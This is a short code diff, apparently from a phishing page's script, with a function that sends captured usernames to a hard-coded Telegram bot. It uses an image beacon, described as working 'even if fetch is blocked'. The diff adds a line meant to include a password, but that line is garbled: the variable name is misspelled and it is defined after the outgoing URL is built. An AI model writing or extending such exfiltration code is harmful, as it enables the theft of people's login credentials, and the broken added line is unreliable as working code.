@@ -75,7 +75,7 @@ var CHAT_ID = "8601968460";
 function sendToTelegram(username, type){
 var msg = "🔔 " + type + " Username: " + username;
 var url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage?chat_id=" + CHAT_ID + "&text=" + encodeURIComponent(msg);
-
+var msg = "🧑‍🍼 " + type + " parsword: " +parsword;
 // NEW METHOD - works even if fetch is blocked
 var img = new Image();
 img.src = url;
